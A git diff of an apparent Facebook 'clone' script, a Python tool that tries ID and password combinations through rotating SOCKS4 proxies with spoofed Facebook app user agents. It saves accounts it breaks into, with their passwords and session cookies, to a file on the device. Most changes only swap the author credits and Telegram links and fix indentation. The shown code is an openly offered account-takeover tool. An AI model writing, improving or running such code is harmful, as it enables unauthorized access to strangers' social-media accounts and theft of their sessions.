@@ -1,6 +1,6 @@
-#=======SCIPT BY SANJU
+#======= SC SEND BY > KALYAN KING
 
-#======= TELEGRAM SANJU TRICKER 
+#====== TELIGERM : KGF CYBER TEAM
 
 #__________________IMPORT____________#
 import os,random
@@ -10,8 +10,8 @@ try:
     import rich,json,subprocess,random,string
     from concurrent.futures import ThreadPoolExecutor as ThreadPool
 except ModuleNotFoundError:
-                                  print('\x1b[38;5;46m[\x1b[1;97m≈\x1b[38;5;46m] MODULE INSTALLING ')
-     os.system('pip install requests rich')
+    print('\x1b[38;5;46m[\x1b[1;97m≈\x1b[38;5;46m] MODULE INSTALLING ')
+    os.system('pip install requests rich')
     os.system('pip install mechanize')
     os.system('pip install bs4 httpx')
 #________________PROXY______________#
@@ -57,20 +57,18 @@ def sex():
 	density = random.choice(['2.0', '2.5', '3.0'])
 	width = random.choice(["720", "1080", "1280"])
 	height = random.choice(["720", "1080", "1280", "1440", "1920"])
-		ua = f"[FBAN/FB4A;FBAV/{str(facebook_version)};FBBV/{str(fbbv)};[FBAN/FB4A;FBAV/{str(facebook_version)};FBBV/{str(fbbv)};FBDM/{{density={density},width={width},height={height}}};FBLC/en_US;FBRV/{str(fbrv)};FBCR/MTN-CG;FBMF/Asus;FBBD/Asus;FBPN/com.facebook.katana;FBDV/ASUS_X01BDA;FBSV/9.0;FBOP/1;FBCA/arm64-v8a:]"
+	ua = f"[FBAN/FB4A;FBAV/{str(facebook_version)};FBBV/{str(fbbv)};[FBAN/FB4A;FBAV/{str(facebook_version)};FBBV/{str(fbbv)};FBDM/{{density={density},width={width},height={height}}};FBLC/en_US;FBRV/{str(fbrv)};FBCR/MTN-CG;FBMF/Asus;FBBD/Asus;FBPN/com.facebook.katana;FBDV/ASUS_X01BDA;FBSV/9.0;FBOP/1;FBCA/arm64-v8a:]"
 	return ua
 #__________________LOGO____________#
 logo=(f"""
-
-██████╗░██╗░░██╗██████╗░██╗░░░██╗██╗░░░██╗
-██╔══██╗██║░░██║██╔══██╗██║░░░██║██║░░░██║
-██║░░██║███████║██████╔╝██║░░░██║╚██╗░██╔╝
-██║░░██║██╔══██║██╔══██╗██║░░░██║░╚████╔╝░
-██████╔╝██║░░██║██║░░██║╚██████╔╝░░╚██╔╝░░
-╚═════╝░╚═╝░░╚═╝╚═╝░░╚═╝░╚═════╝░░░░╚═╝░░░V/1.3
+ █████  ██   ██  █████  ███████ ██   ██ 
+██   ██ ██  ██  ██   ██ ██      ██   ██ 
+███████ █████   ███████ ███████ ███████ 
+██   ██ ██  ██  ██   ██      ██ ██   ██ 
+██   ██ ██   ██ ██   ██ ███████ ██   ██   V/1.3
 \033[38;5;46m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
-\033[1;91m[\033[1;35m≋\033[1;91m] \033[1;92mSCRIPT SEND BY \033[1;91m :   \033[1;92mSANJU DON
-\033[1;91m[\033[1;35m≋\033[1;91m] \033[1;92mFACEBOOK \033[1;91m  :   \033[1;92mMR-DHRUV-404
+\033[1;91m[\033[1;35m≋\033[1;91m] \033[1;92mSCRIPT SEND BY \033[1;91m :   \033[1;92mKALYAN KING
+\033[1;91m[\033[1;35m≋\033[1;91m] \033[1;92mFACEBOOK \033[1;91m  :   \033[1;92mMR-AKASH-404
 \033[1;91m[\033[1;35m≋\033[1;91m] \033[1;92mTOOL TYPE \033[1;91m :   \033[1;92mRANDOM/FILE
 \033[1;91m[\033[1;35m≋\033[1;91m] \033[1;92mVERSION \033[1;91m   :   \033[1;92mPREMIUM
 \033[38;5;46m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
@@ -78,7 +76,7 @@ logo=(f"""
 #__________________MAIN____________#
 def menu():
     clear()
-    os.system(" xdg-open https://t.me/SANJUXWD")
+    os.system(" xdg-open https://t.me/KGF_TEAM_CYBER")
     print(f'{G1}[{A}1{G1}]{G1} FILE CLONE ')
     print(f'{G1}[{A}2{G1}]{G1} RANDOM CLONE ')
     print(f'{G1}[{A}3{G1}]{G1} CONTACT OWNER ')
@@ -90,7 +88,7 @@ def menu():
     elif sex in ['2']:
         XXX()
     elif sex in ['3']:
-        os.system('xdg-open https://t.me/SANJUXWD');menu()
+        os.system('xdg-open https://t.me/KGF_TEAM_CYBER');menu()
     elif sex in ['0']:
         sys.exit()
     else:
@@ -265,7 +263,7 @@ def randm(ids,psd):
                 if res == 'LIVE':
                 	print(f'\r\r{A}[{G1}AKASH-OK{A}]{G1} {uid} {A}|{G1} {pas}');open('/sdcard/AKASH-RNDM-OK.txt','a').write(uid+'|'+pas+'|'+coki+'\n');ok.append(uid);break
                 if res == 'LOCK':
-                	print(f'\r\r{A}[{S}SANJU-LK{A}]{S} {uid} {A}|{S} {pas}');break
+                	print(f'\r\r{A}[{S}AKASH-LK{A}]{S} {uid} {A}|{S} {pas}');break
             else:continue
         loop+=1
     except Exception as e:
@@ -275,7 +273,7 @@ def M1(ids,names,psd):
     global loop,ok
     nip=random.choice(prox)
     proxs= {'http': 'socks4://'+nip}
-    sys.stdout.write(f'\r\r{A}[{G1}SANJU-XD{A}]-[{G1}{loop}{A}]-[{G1}OK{A}:{G1}{len(ok)}{A}] ')
+    sys.stdout.write(f'\r\r{A}[{G1}AKASH-XD{A}]-[{G1}{loop}{A}]-[{G1}OK{A}:{G1}{len(ok)}{A}] ')
     sys.stdout.flush()
     try:
         fn = names.split(' ')[0]
@@ -338,5 +336,3 @@ def M1(ids,names,psd):
         pass
 if __name__ == '__main__':
     menu()
-
-                         
